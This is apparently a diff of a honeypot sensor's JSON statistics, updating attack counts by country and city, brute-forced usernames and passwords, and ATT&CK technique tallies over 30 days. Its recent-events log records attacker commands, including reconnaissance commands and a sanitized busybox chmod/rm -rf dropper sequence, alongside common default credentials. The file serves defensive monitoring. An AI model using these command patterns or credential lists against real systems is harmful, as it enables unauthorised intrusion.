@@ -1,5 +1,5 @@
 {
-  "generated_at": "2027-01-01T00:20:03Z",
+  "generated_at": "2027-01-01T08:06:10Z",
   "window": "30 days",
   "sensor": "arapuca-sa-saopaulo-1",
   "sensor_location": {
@@ -9,38 +9,38 @@
     "country": "Brazil"
   },
   "totals": {
-    "events": 2015448,
-    "attack_events": 1624913,
-    "attackers": 5013,
-    "sessions": 164863,
+    "events": 2021639,
+    "attack_events": 1628657,
+    "attackers": 5047,
+    "sessions": 165587,
     "samples": 72,
     "countries": 123,
     "countries_total": 123,
     "countries_truncated": false,
     "unlocated_events": 54,
-    "classified_events": 391061
+    "classified_events": 393399
   },
   "countries": [
     {
       "iso2": "VN",
       "id": "704",
       "name": "Vietnam",
-      "events": 1137855,
+      "events": 1137868,
       "attackers": 77
     },
     {
       "iso2": "FR",
       "id": "250",
       "name": "France",
-      "events": 252273,
-      "attackers": 191
+      "events": 252394,
+      "attackers": 194
     },
     {
       "iso2": "NL",
       "id": "528",
       "name": "The Netherlands",
-      "events": 52714,
-      "attackers": 288
+      "events": 53073,
+      "attackers": 292
     },
     {
       "iso2": "AD",
@@ -53,57 +53,57 @@
       "iso2": "US",
       "id": "840",
       "name": "United States",
-      "events": 19124,
-      "attackers": 1460
+      "events": 19370,
+      "attackers": 1486
     },
     {
       "iso2": "CN",
       "id": "156",
       "name": "China",
-      "events": 10141,
-      "attackers": 553
+      "events": 10187,
+      "attackers": 554
     },
     {
       "iso2": "GB",
       "id": "826",
       "name": "United Kingdom",
-      "events": 9508,
-      "attackers": 170
+      "events": 9592,
+      "attackers": 172
     },
     {
       "iso2": "KR",
       "id": "410",
       "name": "South Korea",
-      "events": 8587,
-      "attackers": 192
+      "events": 8848,
+      "attackers": 197
     },
     {
       "iso2": "JP",
       "id": "392",
       "name": "Japan",
-      "events": 8151,
+      "events": 8331,
       "attackers": 82
     },
     {
       "iso2": "IN",
       "id": "356",
       "name": "India",
-      "events": 6246,
-      "attackers": 181
+      "events": 6255,
+      "attackers": 183
     },
     {
       "iso2": "HK",
       "id": "344",
       "name": "Hong Kong",
-      "events": 5506,
-      "attackers": 139
+      "events": 5790,
+      "attackers": 143
     },
     {
       "iso2": "DE",
       "id": "276",
       "name": "Germany",
-      "events": 5332,
-      "attackers": 235
+      "events": 5422,
+      "attackers": 244
     },
     {
       "iso2": "MZ",
@@ -116,15 +116,22 @@
       "iso2": "SG",
       "id": "702",
       "name": "Singapore",
-      "events": 4650,
-      "attackers": 107
+      "events": 4730,
+      "attackers": 111
     },
     {
       "iso2": "BR",
       "id": "076",
       "name": "Brazil",
-      "events": 4353,
-      "attackers": 197
+      "events": 4448,
+      "attackers": 200
+    },
+    {
+      "iso2": "ID",
+      "id": "360",
+      "name": "Indonesia",
+      "events": 4140,
+      "attackers": 78
     },
     {
       "iso2": "CO",
@@ -134,18 +141,18 @@
       "attackers": 19
     },
     {
-      "iso2": "ID",
-      "id": "360",
-      "name": "Indonesia",
-      "events": 3339,
-      "attackers": 77
-    },
-    {
       "iso2": "UA",
       "id": "804",
       "name": "Ukraine",
       "events": 3264,
       "attackers": 75
+    },
+    {
+      "iso2": "PH",
+      "id": "608",
+      "name": "Philippines",
+      "events": 2900,
+      "attackers": 11
     },
     {
       "iso2": "FI",
@@ -155,25 +162,18 @@
       "attackers": 20
     },
     {
-      "iso2": "PH",
-      "id": "608",
-      "name": "Philippines",
-      "events": 2198,
-      "attackers": 10
+      "iso2": "RU",
+      "id": "643",
+      "name": "Russia",
+      "events": 2158,
+      "attackers": 164
     },
     {
       "iso2": "UZ",
       "id": "860",
       "name": "Uzbekistan",
-      "events": 2107,
-      "attackers": 15
-    },
-    {
-      "iso2": "RU",
-      "id": "643",
-      "name": "Russia",
-      "events": 2095,
-      "attackers": 162
+      "events": 2115,
+      "attackers": 16
     },
     {
       "iso2": "AR",
@@ -214,8 +214,8 @@
       "iso2": "TW",
       "id": "158",
       "name": "Taiwan",
-      "events": 1533,
-      "attackers": 46
+      "events": 1562,
+      "attackers": 47
     },
     {
       "iso2": "MX",
@@ -228,7 +228,7 @@
       "iso2": "CA",
       "id": "124",
       "name": "Canada",
-      "events": 1335,
+      "events": 1337,
       "attackers": 81
     },
     {
@@ -267,6 +267,13 @@
       "attackers": 25
     },
     {
+      "iso2": "PK",
+      "id": "586",
+      "name": "Pakistan",
+      "events": 687,
+      "attackers": 15
+    },
+    {
       "iso2": "MY",
       "id": "458",
       "name": "Malaysia",
@@ -288,13 +295,6 @@
       "attackers": 22
     },
     {
-      "iso2": "PK",
-      "id": "586",
-      "name": "Pakistan",
-      "events": 599,
-      "attackers": 15
-    },
-    {
       "iso2": "HU",
       "id": "348",
       "name": "Hungary",
@@ -302,11 +302,18 @@
       "attackers": 5
     },
     {
+      "iso2": "KE",
+      "id": "404",
+      "name": "Kenya",
+      "events": 580,
+      "attackers": 9
+    },
+    {
       "iso2": "BE",
       "id": "056",
       "name": "Belgium",
-      "events": 535,
-      "attackers": 166
+      "events": 546,
+      "attackers": 170
     },
     {
       "iso2": "CL",
@@ -314,13 +321,6 @@
       "name": "Chile",
       "events": 530,
       "attackers": 19
-    },
-    {
-      "iso2": "KE",
-      "id": "404",
-      "name": "Kenya",
-      "events": 494,
-      "attackers": 9
     },
     {
       "iso2": "AE",
@@ -375,7 +375,7 @@
       "iso2": "SI",
       "id": "705",
       "name": "Slovenia",
-      "events": 319,
+      "events": 324,
       "attackers": 8
     },
     {
@@ -463,11 +463,25 @@
       "attackers": 11
     },
     {
+      "iso2": "ZM",
+      "id": "894",
+      "name": "Zambia",
+      "events": 154,
+      "attackers": 2
+    },
+    {
       "iso2": "MK",
       "id": "807",
       "name": "North Macedonia",
       "events": 152,
       "attackers": 3
+    },
+    {
+      "iso2": "PT",
+      "id": "620",
+      "name": "Portugal",
+      "events": 149,
+      "attackers": 7
     },
     {
       "iso2": "LT",
@@ -489,13 +503,6 @@
       "name": "Sri Lanka",
       "events": 135,
       "attackers": 2
-    },
-    {
-      "iso2": "PT",
-      "id": "620",
-      "name": "Portugal",
-      "events": 134,
-      "attackers": 6
     },
     {
       "iso2": "PE",
@@ -531,13 +538,6 @@
       "name": "Azerbaijan",
       "events": 92,
       "attackers": 5
-    },
-    {
-      "iso2": "ZM",
-      "id": "894",
-      "name": "Zambia",
-      "events": 88,
-      "attackers": 1
     },
     {
       "iso2": "CD",
@@ -897,9 +897,9 @@
       "city": "Paris",
       "iso2": "FR",
       "country": "France",
-      "lat": 48.8709,
-      "lon": 2.34263,
-      "events": 250275,
+      "lat": 48.8575,
+      "lon": 2.35138,
+      "events": 250276,
       "attackers": 106
     },
     {
@@ -915,10 +915,10 @@
       "city": "Amsterdam",
       "iso2": "NL",
       "country": "The Netherlands",
-      "lat": 52.3676,
-      "lon": 4.90414,
-      "events": 34879,
-      "attackers": 244
+      "lat": 52.3563,
+      "lon": 4.95714,
+      "events": 35234,
+      "attackers": 248
     },
     {
       "city": "Eygelshoven",
@@ -926,7 +926,7 @@
       "country": "The Netherlands",
       "lat": 50.8933,
       "lon": 6.05805,
-      "events": 17689,
+      "events": 17693,
       "attackers": 27
     },
     {
@@ -935,7 +935,7 @@
       "country": "United Kingdom",
       "lat": 52.2999,
       "lon": -0.613313,
-      "events": 6596,
+      "events": 6651,
       "attackers": 4
     },
     {
@@ -944,17 +944,8 @@
       "country": "Japan",
       "lat": 35.6581,
       "lon": 139.752,
-      "events": 6403,
+      "events": 6583,
       "attackers": 4
-    },
-    {
-      "city": "Ashburn",
-      "iso2": "US",
-      "country": "United States",
-      "lat": 39.0438,
-      "lon": -77.4874,
-      "events": 3563,
-      "attackers": 186
     },
     {
       "city": "Hong Kong",
@@ -962,8 +953,17 @@
       "country": "Hong Kong",
       "lat": 22.3193,
       "lon": 114.169,
-      "events": 3431,
-      "attackers": 92
+      "events": 3652,
+      "attackers": 94
+    },
+    {
+      "city": "Ashburn",
+      "iso2": "US",
+      "country": "United States",
+      "lat": 39.0438,
+      "lon": -77.4874,
+      "events": 3564,
+      "attackers": 186
     },
     {
       "city": "",
@@ -973,6 +973,15 @@
       "lon": null,
       "events": 3369,
       "attackers": null
+    },
+    {
+      "city": "Santa Clara",
+      "iso2": "US",
+      "country": "United States",
+      "lat": 37.3986,
+      "lon": -121.964,
+      "events": 2805,
+      "attackers": 311
     },
     {
       "city": "Bogot\u00e1",
@@ -993,13 +1002,22 @@
       "attackers": 19
     },
     {
-      "city": "Santa Clara",
-      "iso2": "US",
-      "country": "United States",
-      "lat": 37.3986,
-      "lon": -121.964,
-      "events": 2674,
-      "attackers": 307
+      "city": "",
+      "iso2": "PH",
+      "country": "Philippines",
+      "lat": null,
+      "lon": null,
+      "events": 2707,
+      "attackers": null
+    },
+    {
+      "city": "Singapore",
+      "iso2": "SG",
+      "country": "Singapore",
+      "lat": 1.35208,
+      "lon": 103.82,
+      "events": 2462,
+      "attackers": 67
     },
     {
       "city": "",
@@ -1011,22 +1029,13 @@
       "attackers": 1
     },
     {
-      "city": "Singapore",
-      "iso2": "SG",
-      "country": "Singapore",
-      "lat": 1.35208,
-      "lon": 103.82,
-      "events": 2398,
-      "attackers": 66
-    },
-    {
       "city": "Seongnam-si (Buljeong-ro)",
       "iso2": "KR",
       "country": "South Korea",
       "lat": 37.3589,
       "lon": 127.115,
-      "events": 2257,
-      "attackers": 66
+      "events": 2394,
+      "attackers": 68
     },
     {
       "city": "Frankfurt am Main",
@@ -1034,8 +1043,8 @@
       "country": "Germany",
       "lat": 50.1109,
       "lon": 8.68213,
-      "events": 2100,
-      "attackers": 156
+      "events": 2111,
+      "attackers": 161
     },
     {
       "city": "Tashkent",
@@ -1065,13 +1074,13 @@
       "attackers": 1
     },
     {
-      "city": "",
-      "iso2": "PH",
-      "country": "Philippines",
-      "lat": null,
-      "lon": null,
-      "events": 2005,
-      "attackers": 1
+      "city": "London",
+      "iso2": "GB",
+      "country": "United Kingdom",
+      "lat": 51.4968,
+      "lon": -0.018337,
+      "events": 2004,
+      "attackers": 100
     },
     {
       "city": "",
@@ -1083,21 +1092,12 @@
       "attackers": 1
     },
     {
-      "city": "London",
-      "iso2": "GB",
-      "country": "United Kingdom",
-      "lat": 51.5134,
-      "lon": -0.0890675,
-      "events": 1976,
-      "attackers": 99
-    },
-    {
       "city": "Jinan",
       "iso2": "CN",
       "country": "China",
-      "lat": 36.6518,
-      "lon": 117.12,
-      "events": 1857,
+      "lat": 36.6683,
+      "lon": 117.021,
+      "events": 1858,
       "attackers": 30
     },
     {
@@ -1169,8 +1169,17 @@
       "country": "United States",
       "lat": 34.0549,
       "lon": -118.243,
-      "events": 1241,
+      "events": 1310,
       "attackers": 77
+    },
+    {
+      "city": "S\u00e3o Paulo",
+      "iso2": "BR",
+      "country": "Brazil",
+      "lat": -23.5558,
+      "lon": -46.6396,
+      "events": 1246,
+      "attackers": 47
     },
     {
       "city": "Augsburg",
@@ -1180,15 +1189,6 @@
       "lon": 10.9161,
       "events": 1237,
       "attackers": 12
-    },
-    {
-      "city": "S\u00e3o Paulo",
-      "iso2": "BR",
-      "country": "Brazil",
-      "lat": -23.5558,
-      "lon": -46.6396,
-      "events": 1233,
-      "attackers": 46
     },
     {
       "city": "",
@@ -1236,6 +1236,15 @@
       "attackers": 35
     },
     {
+      "city": "Singapore (Pioneer)",
+      "iso2": "SG",
+      "country": "Singapore",
+      "lat": 1.32123,
+      "lon": 103.695,
+      "events": 972,
+      "attackers": 25
+    },
+    {
       "city": "Dich Vong",
       "iso2": "VN",
       "country": "Vietnam",
@@ -1245,13 +1254,13 @@
       "attackers": 4
     },
     {
-      "city": "Singapore (Pioneer)",
-      "iso2": "SG",
-      "country": "Singapore",
-      "lat": 1.32123,
-      "lon": 103.695,
-      "events": 956,
-      "attackers": 22
+      "city": "",
+      "iso2": "DE",
+      "country": "Germany",
+      "lat": null,
+      "lon": null,
+      "events": 899,
+      "attackers": 1
     },
     {
       "city": "Istanbul",
@@ -1263,13 +1272,13 @@
       "attackers": 8
     },
     {
-      "city": "",
-      "iso2": "DE",
-      "country": "Germany",
-      "lat": null,
-      "lon": null,
-      "events": 892,
-      "attackers": 1
+      "city": "Phoenix",
+      "iso2": "US",
+      "country": "United States",
+      "lat": 33.466,
+      "lon": -112.012,
+      "events": 844,
+      "attackers": 24
     },
     {
       "city": "",
@@ -1281,15 +1290,6 @@
       "attackers": 1
     },
     {
-      "city": "Phoenix",
-      "iso2": "US",
-      "country": "United States",
-      "lat": 33.4483,
-      "lon": -112.073,
-      "events": 837,
-      "attackers": 24
-    },
-    {
       "city": "Buffalo",
       "iso2": "US",
       "country": "United States",
@@ -1297,6 +1297,15 @@
       "lon": -78.8784,
       "events": 816,
       "attackers": 4
+    },
+    {
+      "city": "",
+      "iso2": "ID",
+      "country": "Indonesia",
+      "lat": null,
+      "lon": null,
+      "events": 795,
+      "attackers": 1
     },
     {
       "city": "Yogyakarta",
@@ -1326,6 +1335,15 @@
       "attackers": 13
     },
     {
+      "city": "Beijing",
+      "iso2": "CN",
+      "country": "China",
+      "lat": 39.9042,
+      "lon": 116.407,
+      "events": 674,
+      "attackers": 59
+    },
+    {
       "city": "Yekaterinburg",
       "iso2": "RU",
       "country": "Russia",
@@ -1342,15 +1360,6 @@
       "lon": 3.20113,
       "events": 665,
       "attackers": 21
-    },
-    {
-      "city": "Beijing",
-      "iso2": "CN",
-      "country": "China",
-      "lat": 39.9042,
-      "lon": 116.407,
-      "events": 645,
-      "attackers": 58
     },
     {
       "city": "La Paz",
@@ -1378,79 +1387,61 @@
       "lon": null,
       "events": 620,
       "attackers": 1
-    },
-    {
-      "city": "Bengaluru",
-      "iso2": "IN",
-      "country": "India",
-      "lat": 12.8498,
-      "lon": 77.6545,
-      "events": 604,
-      "attackers": 28
-    },
-    {
-      "city": "Central",
-      "iso2": "HK",
-      "country": "Hong Kong",
-      "lat": 22.2836,
-      "lon": 114.16,
-      "events": 584,
-      "attackers": 12
     }
   ],
-  "located_events": 1624859,
+  "located_events": 1628603,
   "collecting_since": "2026-11-03T00:00:00Z",
   "collecting_since_exact": true,
   "passwords": [
     {
       "label": "(empty)",
-      "value": 103530
+      "value": 104446
     },
     {
       "label": "(withheld)",
-      "value": 25263
+      "value": 25292
     },
     {
       "label": "12345",
-      "value": 5866
+      "value": 5875
     },
     {
       "label": "123456",
-      "value": 5704
+      "value": 5786
     },
     {
       "label": "password",
-      "value": 5521
+      "value": 5537
     },
     {
       "label": "user",
-      "value": 4443
+      "value": 4445
     },
     {
       "label": "support",
-      "value": 2457
+      "value": 2519
     }
   ],
   "usernames": [
     {
       "label": "root",
-      "value": 115744
+      "value": 116417
     },
     {
       "label": "[username withheld]",
-      "value": 17351
+      "value": 17482
     },
     {
       "label": "admin",
-      "value": 14516
+      "value": 14580
     },
     {
       "label": "user",
-      "value": 7502
+      "value": 7530
     },
     {
       "label": "support",
-      "value": 5261
+      "value": 5384
     }
   ],
   "commands": [
@@ -1517,65 +1508,65 @@
     {
       "username": "root",
       "password": "",
-      "tries": 37355
+      "tries": 37619
     },
     {
       "username": "root",
       "password": "",
-      "tries": 22217,
+      "tries": 22222,
       "password_withheld": true
     },
     {
       "username": "root",
       "password": "12345",
-      "tries": 4993
+      "tries": 4997
     },
     {
       "username": "user",
       "password": "user",
-      "tries": 4385
+      "tries": 4387
     },
     {
       "username": "admin",
       "password": "password",
-      "tries": 4368
+      "tries": 4369
     },
     {
       "username": "admin",
       "password": "",
-      "tries": 3818
+      "tries": 3841
     },
     {
       "username": "[username withheld]",
       "password": "",
-      "tries": 3053
+      "tries": 3075
     },
     {
       "username": "support",
       "password": "",
-      "tries": 2561
+      "tries": 2622
     },
     {
       "username": "support",
       "password": "support",
-      "tries": 2456
+      "tries": 2518
     },
     {
       "username": "user",
       "password": "",
-      "tries": 1513
+      "tries": 1526
     }
   ],
   "techniques": [
     {
       "id": "T1110",
       "name": "Brute Force",
-      "events": 265523
+      "events": 267553
     },
     {
       "id": "T1070.004",
       "name": "File Deletion",
-      "events": 44603
+      "events": 44621
     },
     {
       "id": "T1105",
@@ -1585,27 +1576,27 @@
     {
       "id": "T1059.004",
       "name": "Command and Scripting Interpreter: Unix Shell",
-      "events": 20148
+      "events": 20271
     },
     {
       "id": "T1552.001",
       "name": "Credentials In Files",
-      "events": 13980
+      "events": 14005
     },
     {
       "id": "T1190",
       "name": "Exploit Public-Facing Application",
-      "events": 6556
+      "events": 6564
     },
     {
       "id": "T1021.004",
       "name": "Remote Services: SSH",
-      "events": 3990
+      "events": 4070
     },
     {
       "id": "T1082",
       "name": "System Information Discovery",
-      "events": 2774
+      "events": 2812
     },
     {
       "id": "T1095",
@@ -1615,279 +1606,279 @@
     {
       "id": "T1595.002",
       "name": "Active Scanning: Vulnerability Scanning",
-      "events": 615
+      "events": 631
     }
   ],
   "recent": [
     {
-      "at": "2027-01-01T00:19:00Z",
-      "ip": "2.57.121.x",
-      "country": "GB",
+      "at": "2027-01-01T08:03:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
       "kind": "ssh.auth_attempt",
       "username": "[username withheld]",
       "password": "",
       "command": ""
     },
     {
-      "at": "2027-01-01T00:19:00Z",
-      "ip": "2.57.121.x",
-      "country": "GB",
+      "at": "2027-01-01T08:03:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
       "kind": "ssh.auth_attempt",
       "username": "[username withheld]",
       "password": "",
       "command": ""
     },
     {
-      "at": "2027-01-01T00:19:00Z",
-      "ip": "2.57.121.x",
-      "country": "GB",
-      "kind": "ssh.auth_attempt",
-      "username": "[username withheld]",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2027-01-01T00:19:00Z",
-      "ip": "2.57.121.x",
-      "country": "GB",
-      "kind": "ssh.auth_attempt",
-      "username": "[username withheld]",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2027-01-01T00:19:00Z",
-      "ip": "200.175.149.x",
-      "country": "BR",
-      "kind": "ssh.auth_attempt",
-      "username": "[username withheld]",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2027-01-01T00:19:00Z",
-      "ip": "200.175.149.x",
-      "country": "BR",
-      "kind": "ssh.auth_attempt",
-      "username": "[username withheld]",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2027-01-01T00:19:00Z",
-      "ip": "200.175.149.x",
-      "country": "BR",
+      "at": "2027-01-01T08:03:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
       "kind": "ssh.auth_attempt",
       "username": "root",
       "password": "",
       "command": ""
     },
     {
-      "at": "2027-01-01T00:19:00Z",
-      "ip": "200.175.149.x",
-      "country": "BR",
+      "at": "2027-01-01T08:03:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
       "kind": "ssh.auth_attempt",
       "username": "root",
       "password": "",
       "command": ""
     },
     {
-      "at": "2027-01-01T00:19:00Z",
-      "ip": "200.175.149.x",
-      "country": "BR",
+      "at": "2027-01-01T08:02:00Z",
+      "ip": "41.215.133.x",
+      "country": "KE",
+      "kind": "ssh.auth_attempt",
+      "username": "admin",
+      "password": "",
+      "command": ""
+    },
+    {
+      "at": "2027-01-01T08:02:00Z",
+      "ip": "41.215.133.x",
+      "country": "KE",
+      "kind": "ssh.auth_attempt",
+      "username": "admin",
+      "password": "",
+      "command": ""
+    },
+    {
+      "at": "2027-01-01T08:02:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
+      "kind": "ssh.auth_attempt",
+      "username": "root",
+      "password": "",
+      "command": ""
+    },
+    {
+      "at": "2027-01-01T08:02:00Z",
+      "ip": "41.215.133.x",
+      "country": "KE",
+      "kind": "ssh.auth_attempt",
+      "username": "root",
+      "password": "",
+      "command": ""
+    },
+    {
+      "at": "2027-01-01T08:02:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
+      "kind": "ssh.auth_attempt",
+      "username": "root",
+      "password": "",
+      "command": ""
+    },
+    {
+      "at": "2027-01-01T08:02:00Z",
+      "ip": "41.215.133.x",
+      "country": "KE",
+      "kind": "ssh.auth_attempt",
+      "username": "root",
+      "password": "",
+      "command": ""
+    },
+    {
+      "at": "2027-01-01T08:02:00Z",
+      "ip": "41.215.133.x",
+      "country": "KE",
+      "kind": "ssh.auth_attempt",
+      "username": "root",
+      "password": "",
+      "command": ""
+    },
+    {
+      "at": "2027-01-01T08:02:00Z",
+      "ip": "41.215.133.x",
+      "country": "KE",
+      "kind": "ssh.auth_attempt",
+      "username": "root",
+      "password": "",
+      "command": ""
+    },
+    {
+      "at": "2027-01-01T08:02:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
+      "kind": "ssh.auth_attempt",
+      "username": "root",
+      "password": "123456",
+      "command": ""
+    },
+    {
+      "at": "2027-01-01T08:02:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
+      "kind": "ssh.auth_attempt",
+      "username": "root",
+      "password": "",
+      "command": ""
+    },
+    {
+      "at": "2027-01-01T08:02:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
+      "kind": "ssh.auth_attempt",
+      "username": "root",
+      "password": "",
+      "command": ""
+    },
+    {
+      "at": "2027-01-01T08:02:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
+      "kind": "ssh.auth_attempt",
+      "username": "root",
+      "password": "",
+      "command": ""
+    },
+    {
+      "at": "2027-01-01T08:02:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
       "kind": "ssh.auth_attempt",
       "username": "[username withheld]",
       "password": "",
       "command": ""
     },
     {
-      "at": "2027-01-01T00:19:00Z",
-      "ip": "200.175.149.x",
-      "country": "BR",
+      "at": "2027-01-01T08:02:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
       "kind": "ssh.auth_attempt",
       "username": "[username withheld]",
       "password": "",
       "command": ""
     },
     {
-      "at": "2027-01-01T00:19:00Z",
-      "ip": "200.175.149.x",
-      "country": "BR",
+      "at": "2027-01-01T08:02:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
       "kind": "ssh.auth_attempt",
       "username": "root",
       "password": "",
       "command": ""
     },
     {
-      "at": "2027-01-01T00:19:00Z",
-      "ip": "200.175.149.x",
-      "country": "BR",
+      "at": "2027-01-01T08:02:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
       "kind": "ssh.auth_attempt",
       "username": "root",
       "password": "",
       "command": ""
     },
     {
-      "at": "2027-01-01T00:16:00Z",
-      "ip": "45.249.246.x",
-      "country": "HK",
-      "kind": "ssh.auth_attempt",
-      "username": "root",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2027-01-01T00:16:00Z",
-      "ip": "45.249.246.x",
-      "country": "HK",
-      "kind": "ssh.auth_attempt",
-      "username": "root",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2027-01-01T00:16:00Z",
-      "ip": "45.249.246.x",
-      "country": "HK",
-      "kind": "ssh.auth_attempt",
-      "username": "[username withheld]",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2027-01-01T00:16:00Z",
-      "ip": "45.249.246.x",
-      "country": "HK",
-      "kind": "ssh.auth_attempt",
-      "username": "[username withheld]",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2027-01-01T00:16:00Z",
-      "ip": "45.249.246.x",
-      "country": "HK",
-      "kind": "ssh.auth_attempt",
-      "username": "root",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2027-01-01T00:16:00Z",
-      "ip": "45.249.246.x",
-      "country": "HK",
-      "kind": "ssh.auth_attempt",
-      "username": "root",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2027-01-01T00:16:00Z",
-      "ip": "45.249.246.x",
-      "country": "HK",
-      "kind": "ssh.auth_attempt",
-      "username": "[username withheld]",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2027-01-01T00:16:00Z",
-      "ip": "45.249.246.x",
-      "country": "HK",
-      "kind": "ssh.auth_attempt",
-      "username": "[username withheld]",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2026-12-31T23:46:00Z",
-      "ip": "167.71.225.x",
-      "country": "IN",
-      "kind": "telnet.command",
+      "at": "2027-01-01T08:02:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
+      "kind": "ssh.command",
       "username": "",
       "password": "",
-      "command": "<program>"
+      "command": "uname -s -v -n -r -m"
     },
     {
-      "at": "2026-12-31T23:46:00Z",
-      "ip": "167.71.225.x",
-      "country": "IN",
-      "kind": "telnet.command",
+      "at": "2027-01-01T08:02:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
+      "kind": "ssh.command",
       "username": "",
       "password": "",
-      "command": "enable"
+      "command": "uname -s -v -n -r -m"
     },
     {
-      "at": "2026-12-31T22:57:00Z",
+      "at": "2027-01-01T08:02:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
+      "kind": "ssh.command",
+      "username": "",
+      "password": "",
+      "command": "uname -s -v -n -r -m"
+    },
+    {
+      "at": "2027-01-01T08:02:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
+      "kind": "ssh.command",
+      "username": "",
+      "password": "",
+      "command": "uname -s -v -n -r -m"
+    },
+    {
+      "at": "2027-01-01T08:02:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
+      "kind": "ssh.command",
+      "username": "",
+      "password": "",
+      "command": "uname -s -v -n -r -m"
+    },
+    {
+      "at": "2027-01-01T08:01:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
+      "kind": "ssh.command",
+      "username": "",
+      "password": "",
+      "command": "uname -s -v -n -r -m"
+    },
+    {
+      "at": "2027-01-01T08:01:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
+      "kind": "ssh.command",
+      "username": "",
+      "password": "",
+      "command": "uname -s -v -n -r -m"
+    },
+    {
+      "at": "2027-01-01T08:01:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
+      "kind": "ssh.command",
+      "username": "",
+      "password": "",
+      "command": "uname -s -v -n -r -m"
+    },
+    {
+      "at": "2027-01-01T08:01:00Z",
+      "ip": "202.10.37.x",
+      "country": "ID",
+      "kind": "ssh.command",
+      "username": "",
+      "password": "",
+      "command": "uname -s -v -n -r -m"
+    },
+    {
+      "at": "2027-01-01T08:01:00Z",
       "ip": "164.92.115.x",
       "country": "US",
       "kind": "telnet.command",
       "username": "",
       "password": "",
       "command": "busybox <program>"
-    },
-    {
-      "at": "2026-12-31T22:57:00Z",
-      "ip": "164.92.115.x",
-      "country": "US",
-      "kind": "telnet.command",
-      "username": "",
-      "password": "",
-      "command": "sh"
-    },
-    {
-      "at": "2026-12-31T22:57:00Z",
-      "ip": "164.92.115.x",
-      "country": "US",
-      "kind": "telnet.command",
-      "username": "",
-      "password": "",
-      "command": "shell"
-    },
-    {
-      "at": "2026-12-31T22:57:00Z",
-      "ip": "164.92.115.x",
-      "country": "US",
-      "kind": "telnet.command",
-      "username": "",
-      "password": "",
-      "command": "system"
-    },
-    {
-      "at": "2026-12-31T22:57:00Z",
-      "ip": "164.92.115.x",
-      "country": "US",
-      "kind": "telnet.command",
-      "username": "",
-      "password": "",
-      "command": "<program>"
-    },
-    {
-      "at": "2026-12-31T22:57:00Z",
-      "ip": "164.92.115.x",
-      "country": "US",
-      "kind": "telnet.command",
-      "username": "",
-      "password": "",
-      "command": "enable"
-    },
-    {
-      "at": "2026-12-31T22:48:00Z",
-      "ip": "222.113.207.x",
-      "country": "KR",
-      "kind": "telnet.command",
-      "username": "",
-      "password": "",
-      "command": "busybox chmod 777 <file>; <program> > <file>; busybox chmod 777 <file>; <program> <text>; rm -rf <file>"
-    },
-    {
-      "at": "2026-12-31T22:48:00Z",
-      "ip": "222.113.207.x",
-      "country": "KR",
-      "kind": "telnet.command",
-      "username": "",
-      "password": "",
-      "command": "echo <text> >> <file> && busybox <program>"
     }
   ],
   "truncated": {
@@ -1902,385 +1893,385 @@
   },
   "daily": [
     {
-      "at": "2026-12-03T00:19:53Z",
-      "count": 16256,
+      "at": "2026-12-03T08:05:55Z",
+      "count": 11736,
       "partial": false
     },
     {
-      "at": "2026-12-04T00:19:53Z",
-      "count": 11579,
+      "at": "2026-12-04T08:05:55Z",
+      "count": 12325,
       "partial": false
     },
     {
-      "at": "2026-12-05T00:19:53Z",
-      "count": 19674,
+      "at": "2026-12-05T08:05:55Z",
+      "count": 17737,
       "partial": false
     },
     {
-      "at": "2026-12-06T00:19:53Z",
-      "count": 24079,
+      "at": "2026-12-06T08:05:55Z",
+      "count": 32845,
       "partial": false
     },
     {
-      "at": "2026-12-07T00:19:53Z",
-      "count": 27762,
+      "at": "2026-12-07T08:05:55Z",
+      "count": 19687,
       "partial": false
     },
     {
-      "at": "2026-12-08T00:19:53Z",
-      "count": 16610,
+      "at": "2026-12-08T08:05:55Z",
+      "count": 21178,
       "partial": false
     },
     {
-      "at": "2026-12-09T00:19:53Z",
-      "count": 13580,
+      "at": "2026-12-09T08:05:55Z",
+      "count": 9980,
       "partial": false
     },
     {
-      "at": "2026-12-10T00:19:53Z",
-      "count": 24254,
+      "at": "2026-12-10T08:05:55Z",
+      "count": 49901,
       "partial": false
     },
     {
-      "at": "2026-12-11T00:19:53Z",
-      "count": 89942,
+      "at": "2026-12-11T08:05:55Z",
+      "count": 85936,
       "partial": false
     },
     {
-      "at": "2026-12-12T00:19:53Z",
-      "count": 93464,
+      "at": "2026-12-12T08:05:55Z",
+      "count": 102259,
       "partial": false
     },
     {
-      "at": "2026-12-13T00:19:53Z",
-      "count": 121589,
+      "at": "2026-12-13T08:05:55Z",
+      "count": 127225,
       "partial": false
     },
     {
-      "at": "2026-12-14T00:19:53Z",
-      "count": 97653,
+      "at": "2026-12-14T08:05:55Z",
+      "count": 86528,
       "partial": false
     },
     {
